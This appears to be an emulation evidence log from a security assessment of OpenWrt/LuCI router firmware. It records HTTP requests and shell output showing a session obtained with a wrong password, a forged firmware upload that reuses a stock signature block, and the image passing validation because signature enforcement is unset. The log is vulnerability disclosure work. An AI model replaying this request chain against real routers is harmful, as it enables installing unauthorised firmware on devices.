@@ -1,0 +1,64 @@
+# B06-27 emulation evidence, part 2/2 - same VM session, continues part 1
+
+## JSON-RPC file.exec: /sbin/sysupgrade --test /tmp/firmware.bin   (= first call of the LuCI flash page, flash.js:203)
+(http) POST /cgi-bin/luci/admin/ubus    Cookie: sysauth=<session obtained with the wrong password>
+{"id":1,"jsonrpc":"2.0","result":[0,{"code":0}]}
+
+## JSON-RPC file.exec: /sbin/sysupgrade /tmp/firmware.bin   (= 'Continue' button, flash.js:333 - no --force, image is 'valid')
+(http) POST /cgi-bin/luci/admin/ubus
+stderr> Mon Dec 28 08:50:14 UTC 2026 upgrade: Saving config files...
+stderr> Mon Dec 28 08:50:14 UTC 2026 upgrade: Commencing upgrade. Closing all shell sessions.
+stderr> Command failed: Not found      # hand-off "ubus call system sysupgrade" (sysupgrade:378): procd is not init in the harness
+"code": 4
+
+## write stage (do_stage2 -> platform_do_upgrade -> default_do_upgrade, common.sh:301-310). QEMU has no flash, so `mtd` is
+## a stand-in in PATH that only records its arguments and hashes what it would write
+(guest) $ PATH=/tmp/fb:$PATH; . /lib/upgrade/common.sh; PART_NAME=firmware; default_do_upgrade /tmp/firmware.bin; cat /tmp/fb/mtd.log
+[   76.026399] sh (1): drop_caches: 3
+bd4e0b68a14cd3c579cac1a13184a7a92eca13d50198f83f50f36e0d9e6723dd  -
+upgrade_rc=1      # return status of the upstream function ([ $? -ne 0 ] test), not of the write
+mtd write - firmware
+
+## second forged file: same payload + the STOCK image's genuine signature block (forged_vendorsig.bin, 4897 bytes)
+(http) POST /cgi-bin/cgi-upload    sessionid=<sid>, filename=/tmp/firmware.bin, filedata=forged_vendorsig.bin (4897 bytes)
+HTTP/1.1 200 OK
+{
+	"size": 4897,
+	"checksum": "287edf7bc015140a72508f6e6f98182d",
+	"sha256sum": "691e102b4a78ef6664df35775fd85b502323db6805af00342085806184d8bbeb"
+}
+
+
+(guest) $ sha256sum /tmp/firmware.bin
+691e102b4a78ef6664df35775fd85b502323db6805af00342085806184d8bbeb  /tmp/firmware.bin
+(guest) $ rm -f /tmp/x.ucert; fwtool -q -s /tmp/x.ucert /tmp/firmware.bin; echo rc=$?
+fwtool_-s_rc=0        # a signature block IS present (made over the stock image, invalid for this payload)
+(guest) $ /usr/libexec/validate_firmware_image /tmp/firmware.bin; echo validate_rc=$?
+{
+	"tests": {
+		"fwtool_signature": true,
+		"fwtool_device_match": true
+	},
+	"valid": true,
+	"forceable": true,
+	"allow_backup": true
+}
+validate_rc=0
+(http) POST /cgi-bin/luci/admin/ubus    file.exec: /sbin/sysupgrade --test /tmp/firmware.bin
+{"id":1,"jsonrpc":"2.0","result":[0,{"code":0}]}
+
+## counterfactual: same device, same file, with REQUIRE_IMAGE_SIGNATURE=1 (never set anywhere in the firmware)
+(guest) $ REQUIRE_IMAGE_SIGNATURE=1 /usr/libexec/validate_firmware_image /tmp/firmware.bin; echo validate_rc=$?
+{
+	"tests": {
+		"fwtool_signature": false,
+		"fwtool_device_match": true
+	},
+	"valid": false,
+	"forceable": true,
+	"allow_backup": true
+}
+validate_rc=0
+(guest) $ REQUIRE_IMAGE_SIGNATURE=1 /sbin/sysupgrade --test /tmp/firmware.bin; echo sysupgrade_rc=$?
+Image check failed.
+sysupgrade_rc=1
